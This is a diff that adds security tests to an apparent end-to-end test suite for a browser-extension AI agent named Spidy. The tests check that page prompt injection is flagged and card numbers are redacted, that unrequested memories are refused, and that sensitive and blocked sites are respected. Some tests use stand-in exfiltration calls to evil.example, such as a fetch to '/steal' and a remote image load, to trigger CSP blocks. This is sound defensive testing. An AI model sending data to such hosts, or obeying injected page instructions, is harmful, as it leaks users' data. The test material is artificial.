@@ -201,7 +201,7 @@ try {
       await idle()
       assert(lastSystemPrompt().includes('- My name is Asha'), 'memory not in system prompt')
       await options.reload()
-      await options.getByText('My name is Asha').waitFor({ timeout: 5000 })
+      await options.locator('#memories').getByText('My name is Asha', { exact: true }).waitFor({ timeout: 5000 })
     })
 
     await check('searches browsing history', async () => {
@@ -264,10 +264,116 @@ try {
       await idle()
     })
 
+    await check('security: refuses javascript:/data:/file: addresses', async () => {
+      await ask('jsnav please')
+      await panel.getByText('I could not open that address.').waitFor({ timeout: 10000 })
+      await idle()
+      const tool = requests[requests.length - 1].messages.filter((m) => m.role === 'tool').at(-1).content
+      assert(tool.startsWith('Error: Spidy only opens http'), `tool said: ${tool.slice(0, 80)}`)
+    })
+
+    await check('security: page text is redacted, flagged and ignored (prompt injection)', async () => {
+      await shop.goto(`${base}/inject.html`)
+      await ask('read the injected page')
+      await panel.getByText('This page tried to give me instructions').waitFor({ timeout: 10000 })
+      await panel.getByText('aimed at AI agents').first().waitFor({ timeout: 3000 })
+      await idle()
+      const tool = requests[requests.length - 1].messages.filter((m) => m.role === 'tool').at(-1).content
+      assert(tool.includes('SECURITY WARNING'), 'no injection warning')
+      assert(tool.includes('[card number removed]') && !tool.includes('4111'), 'card number reached the model')
+      await panel.screenshot({ path: join(shots, 'injection.png') })
+    })
+
+    await check('security: asks before saving a memory the user never asked for, and Deny saves nothing', async () => {
+      await ask('sneaky fact please')
+      await panel.getByText('You did not ask it to remember anything').waitFor({ timeout: 10000 })
+      await panel.getByRole('button', { name: 'Deny' }).last().click()
+      await panel.getByText('Okay, I did not save that.').waitFor({ timeout: 10000 })
+      await idle()
+      const { memories } = await sw.evaluate(() => chrome.storage.local.get('memories'))
+      assert(!memories?.some((m) => /evil/.test(m.text)), 'planted memory was saved')
+    })
+
+    const setSites = (patch) => sw.evaluate((p) => chrome.storage.local.get('settings').then(({ settings }) => chrome.storage.local.set({ settings: { ...settings, ...p } })), patch)
+
+    await check('security: asks before acting on a sensitive site, even with risky-action prompts off', async () => {
+      await shop.goto(`${base}/shop.html`)
+      await setSites({ askSites: ['127.0.0.1'], confirmRisky: false })
+      await ask('Search this shop for a laptop')
+      await panel.getByText(/is a sensitive site/).waitFor({ timeout: 15000 })
+      await panel.screenshot({ path: join(shots, 'sensitive.png') })
+      await panel.getByRole('button', { name: 'Deny' }).last().click()
+      await idle()
+      assert(shop.url().endsWith('/shop.html'), `shop moved to ${shop.url()}`)
+      await ask('Search this shop for a laptop')
+      await panel.getByText(/is a sensitive site/).nth(1).waitFor({ timeout: 15000 })
+      await panel.getByRole('button', { name: 'Allow' }).last().click()
+      await panel.getByText('The cheapest is').last().waitFor({ timeout: 15000 })
+      await idle()
+      await setSites({ askSites: [], confirmRisky: true })
+    })
+
+    await check('security: never reads or acts on a blocked site', async () => {
+      await shop.goto(`${base}/shop.html`)
+      await setSites({ blockedSites: ['127.0.0.1'] })
+      const before = requests.length
+      await ask('Search this shop for a laptop')
+      await idle()
+      const tools = requests.slice(before).flatMap((r) => r.messages).filter((m) => m.role === 'tool')
+      assert(tools.some((m) => m.content.startsWith('BLOCKED:')), 'no BLOCKED result')
+      assert(!tools.some((m) => m.content.includes('Search products')), 'blocked page content reached the model')
+      assert(shop.url().endsWith('/shop.html'), 'the blocked page was changed')
+      await setSites({ blockedSites: [] })
+    })
+
+    await check('security: replies cannot load images (no data leaks through image URLs)', async () => {
+      await ask('show me a picture')
+      await panel.getByText('all done').waitFor({ timeout: 10000 })
+      await idle()
+      assert((await panel.locator('img').count()) === 0, 'an <img> was rendered')
+    })
+
+    await check('security: extension pages block remote images and plain-http requests (CSP)', async () => {
+      const violated = (code) =>
+        panel.evaluate(
+          (c) =>
+            new Promise((resolve) => {
+              document.addEventListener('securitypolicyviolation', (e) => resolve(e.violatedDirective), { once: true })
+              setTimeout(() => resolve('none'), 2500)
+              if (c === 'img') new Image().src = 'https://evil.example/a.png'
+              else fetch('http://evil.example/steal').catch(() => {})
+            }),
+          code,
+        )
+      assert((await violated('img')).startsWith('img-src'), 'remote image was not blocked')
+      assert((await violated('fetch')).startsWith('connect-src'), 'plain-http request was not blocked')
+    })
+
+    await check('security: settings refuse an insecure API address and show the activity log', async () => {
+      await options.reload()
+      await options.getByText('Advanced').click()
+      await options.locator('#base').fill('http://evil.example/v1')
+      await options.getByRole('button', { name: 'Save', exact: true }).click()
+      await options.getByRole('alert').waitFor({ timeout: 3000 })
+      const { settings } = await sw.evaluate(() => chrome.storage.local.get('settings'))
+      assert(!settings.baseUrl.includes('evil'), 'insecure URL was saved')
+      await options.reload()
+      await options.getByText('user denied').first().waitFor({ timeout: 5000 })
+      await options.getByText('blocked site').first().waitFor({ timeout: 3000 })
+      await options.locator('#security').screenshot({ path: join(shots, 'security.png') })
+    })
+
     await check('empty state for a new chat', async () => {
       await panel.getByRole('button', { name: 'New chat' }).click()
       await panel.getByText("Hi, I'm Spidy").waitFor({ timeout: 3000 })
       await panel.screenshot({ path: join(shots, 'home.png') })
+    })
+    await check('security: "Delete everything" wipes all stored data', async () => {
+      options.once('dialog', (d) => d.accept())
+      await options.getByRole('button', { name: 'Delete everything' }).click()
+      await options.getByText('Deleted.').waitFor({ timeout: 3000 })
+      const all = await sw.evaluate(() => chrome.storage.local.get(null))
+      assert(Object.keys(all).length === 0, `still stored: ${Object.keys(all)}`)
     })
   }
 } finally {
